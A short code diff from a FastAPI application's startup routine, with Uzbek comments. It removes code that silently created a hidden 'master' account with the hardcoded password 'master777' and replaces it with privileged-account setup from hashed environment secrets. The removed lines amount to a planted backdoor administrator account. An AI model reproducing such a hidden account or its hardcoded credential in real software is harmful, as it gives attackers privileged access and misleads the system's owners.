@@ -53,19 +53,9 @@ async def lifespan(_: FastAPI):
                 from .seed import main as seed_db
                 seed_db()
 
-        with SessionLocal() as sdb:
-            m_user = sdb.scalar(select(User).where(User.username == "master"))
-            if not m_user:
-                sdb.add(User(
-                    username="master",
-                    full_name="Tizim Muhandisi",
-                    role="master",
-                    password_hash=hash_password("master777"),
-                    is_active=True,
-                    can_login=True,
-                ))
-                sdb.commit()
-                print("Yashirin master hisobi yaratildi!")
+        # Master/admin parollari faqat muhitdagi xeshdan olinadi (kodda parol yo'q)
+        from .account_secrets import sync_privileged_accounts
+        sync_privileged_accounts()
     except Exception as e:
         print(f"Boshlang'ich seed xabari: {e}")
     yield
